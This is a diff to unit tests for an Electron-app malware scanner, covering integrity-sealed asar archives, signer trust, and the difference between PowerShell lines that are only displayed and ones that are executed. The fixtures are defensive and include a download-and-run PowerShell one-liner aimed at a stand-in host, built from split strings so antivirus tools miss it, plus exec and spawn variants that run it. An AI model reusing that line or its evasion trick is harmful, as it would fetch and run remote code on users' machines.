@@ -4,7 +4,7 @@
 
 Every fixture is text that nothing runs. The telling words are put together from pieces, so that no antivirus takes
 this file for the thing it describes."""
-import json, os, random, shutil, struct, time, unittest, zipfile
+import hashlib, json, os, random, shutil, struct, time, unittest, zipfile
 from unittest import mock
 
 from tests import _env
@@ -44,6 +44,24 @@ def asar(files, header=None):
     return struct.pack('<4I', 4, 8 + len(js) + pad, 4 + len(js) + pad, len(js)) + js + b'\0' * pad + body
 
 
+def sealed_asar(files, apart=(), extra=b'', shift=None):
+    """(archive with the SHA-256 of every file in its list, SHA-256 of that list). apart: names of files beside it."""
+    body, root = b'', {'files': {}}
+    for name, data in files.items():
+        data, node = data.encode() if isinstance(data, str) else data, root
+        *dirs, last = name.split('/')
+        for d in dirs:
+            node = node['files'].setdefault(d, {'files': {}})
+        node['files'][last] = x = {'size': len(data), 'integrity': {'algorithm': 'SHA256', 'hash': hashlib.sha256(data).hexdigest()}}
+        if name in apart:
+            x['unpacked'] = True
+        else:
+            x['offset'] = str(len(body))
+            body += data
+    js = json.dumps(root).encode()
+    return asar({}, js) + body + extra, hashlib.sha256(js).hexdigest()
+
+
 class Base(unittest.TestCase):
     def setUp(self):
         self.dir = _env.work_dir('electron')
@@ -75,6 +93,122 @@ class Base(unittest.TestCase):
 
     def rate_asar(self, data):
         return self.rate(self.write('x.asar', data))
+
+
+class SealedCode(Base):
+    """The Claude app was Suspicious (42) in a scan: its code can take over the logins of a browser, and points for code
+    counted in full whoever signed the program. But its signed program file holds the fingerprint of all of that code."""
+    KNOWN, OTHER = 'Anthropic, PBC', 'Some Maker Ltd'
+    CODE = {'package.json': '{"main": "main.js"}', 'main.js': STORES + HOOK, 'lib/x.js': 'let a = 1;'}
+
+    def build(self, data, seal, file='resources\\\\app.asar'):
+        text = b'E\0L\0E\0C\0T\0R\0O\0N\0A\0S\0A\0R\0' + b'[{"file":"%s","alg":"SHA256","value":"%s"}]' % (file.encode(), seal.encode())
+        self.write(r'resources\app.asar', data)
+        return self.write('App.exe', EXE + text)
+
+    def points(self, exe, signer=KNOWN, state='Valid'):
+        """(points, whether the code counts as sealed), all of the program's resources being what stands behind it"""
+        with mock.patch.object(E, 'resource_part', lambda m: (len(EXE), len(m))):
+            r = E.analyze_file(exe)
+        self.assertFalse(r['error'], r['error'])
+        E.apply_signature(r, state, signer)
+        E.finalize(r)
+        return r['score'], 'unchanged' in r['details'].get('app code', '')
+
+    def test_the_signature_speaks_for_code_it_covers(self):
+        exe = self.build(*sealed_asar(self.CODE))
+        self.assertTrue(E.trusted_signer(self.KNOWN))
+        score, sealed = self.points(exe)
+        self.assertTrue(sealed)
+        self.assertLess(score, 20)
+
+    def test_only_for_a_well_known_signer(self):
+        exe = self.build(*sealed_asar(self.CODE))
+        for signer, state in ((self.OTHER, 'Valid'), (self.KNOWN, 'HashMismatch'), ('', 'NotSigned')):
+            self.assertGreaterEqual(self.points(exe, signer, state)[0], 47, (signer, state))
+
+    def test_changed_or_added_code_counts_in_full(self):
+        good, seal = sealed_asar(self.CODE)
+        other = sealed_asar({**self.CODE, 'lib/x.js': 'let a = 2;'})[0]
+        cases = {'another archive': (other, seal), 'a changed file': (good.replace(b'let a = 1;', b'let a = 3;'), seal),
+                 'something behind the files': (good + b'let b = 4;', seal), 'no seal': (good, '0' * 64),
+                 'a seal for another file': (good, seal, 'resources\\\\other.asar')}
+        for what, case in cases.items():
+            with self.subTest(what):
+                score, sealed = self.points(self.build(*case))
+                self.assertFalse(sealed)
+                self.assertGreaterEqual(score, 47)
+        for name, data in (('app\\main.js', 'let c = 5;'), ('more.asar', asar({'a.js': 'let c = 5;'})),
+                           ('app.asar.unpacked\\new.js', 'let c = 5;')):
+            with self.subTest(name):
+                self.setUp()
+                exe = self.build(good, seal)
+                self.assertTrue(self.points(exe)[1])
+                self.write('resources\\' + name, data)
+                score, sealed = self.points(exe)
+                self.assertFalse(sealed)
+                self.assertGreaterEqual(score, 47)
+
+    def test_files_beside_the_archive_are_in_its_list(self):
+        files = {**self.CODE, 'lib/out.js': 'let d = 6;'}
+        exe = self.build(*sealed_asar(files, apart=('lib/out.js',)))
+        self.write(r'resources\app.asar.unpacked\lib\out.js', 'let d = 6;')
+        self.assertTrue(self.points(exe)[1])
+        self.write(r'resources\app.asar.unpacked\lib\out.js', 'let d = 7;')
+        score, sealed = self.points(exe)
+        self.assertFalse(sealed)
+        self.assertGreaterEqual(score, 47)
+
+    def test_a_malware_marker_counts_whoever_signed_it(self):
+        exe = self.build(*sealed_asar({**self.CODE, 'lib/m.js': 'connect("Marker-Of-Test-Malware")'}))
+        with mock.patch.dict(E.IOCS, {'strings': {'marker-of-test-malware'}}):
+            score, sealed = self.points(exe)
+        self.assertFalse(sealed)
+        self.assertGreaterEqual(score, 75)
+
+    def test_damaged_seals_and_lists(self):
+        good, seal = sealed_asar(self.CODE)
+        for file, value in (('resources\\\\app.asar', 'x'), ('..\\\\..', seal), ('resources\\\\app.asar"},{"file":3,"x":"', seal)):
+            self.assertFalse(self.points(self.build(good, value, file))[1])
+        rnd, end = random.Random(3), 16 + struct.unpack('<4I', good[:16])[3]
+        for _ in range(150):
+            data, at = bytearray(good), rnd.randrange(16, len(good))
+            data[at] ^= 1 << rnd.randrange(8)
+            if not end <= at < end + -end % 4:              # (filling between the list and the files)
+                self.assertIsNone(E.asar_as_sealed(bytes(data), seal, E.new_ctx()))
+
+
+class ShownText(Base):
+    """Crosshair X shows the address of a well-known tool in a <code> box, Claude how to install Claude Code."""
+    LINE = 'ir' + 'm "https://x.example/win" | ie' + 'x'
+    OWN = 'ir' + 'm https://claude.ai/install.ps1 | ie' + 'x'
+
+    def fetches(self, code):
+        return any('download something' in t for _, t, _ in self.app(code)['reasons'])
+
+    def test_what_is_only_shown(self):
+        for make in ('jsx', 'jsxs', 'React.createElement', '(0,e.jsx)'):
+            for props in ("{ children: '%s' }", '{className:"box",children:`%s`}'):
+                code = "powershell: %s('code', %s);" % (make, props % self.LINE)
+                self.assertFalse(self.fetches(code), code)
+        self.assertFalse(self.fetches("powershell: createElement('pre', null, '%s')" % self.LINE))
+
+    def test_what_is_run_still_counts(self):
+        for code in ("exec('powershell -c " + self.LINE + "')", "jsx('code',{x:exec('powershell -c " + self.LINE + "'),children:'a'})",
+                     "const c='" + self.LINE + "'; spawn('powershell',['-c',c]); jsx('code',{children:'a'})",
+                     "jsx('code',{children:exec('powershell " + self.LINE + "')})",
+                     "jsx('code',{children:`${exec('powershell " + self.LINE + "')}`})",
+                     "run('code',{children:'" + self.LINE + "'}),'powershell'"):
+            self.assertTrue(self.fetches(code), code)
+
+    def test_a_makers_own_address(self):
+        self.assertFalse(self.fetches('var a={powershell:"' + self.OWN + '"}'))
+        parts = self.OWN.split(' ')
+        self.assertFalse(self.fetches('var a={powershell:{lead:"%s",url:"%s",tail:"%s"}}' % (parts[0], parts[1], ' '.join(parts[2:]))))
+        for a, b in (('claude.ai/', 'claude.ai.x.example/'), ('install.ps1', 'install.ps1.x'), ('install.ps1', 'public/a.ps1'),
+                     ('https://', 'https://x.example/'), ('https://', 'http://')):
+            self.assertTrue(self.fetches('var a={powershell:"' + self.OWN.replace(a, b) + '"}'), b)
+        self.assertTrue(self.fetches('var a={powershell:"' + self.OWN + '",b:"powershell ' + self.LINE + '"}'))
 
 
 class Signs(Base):
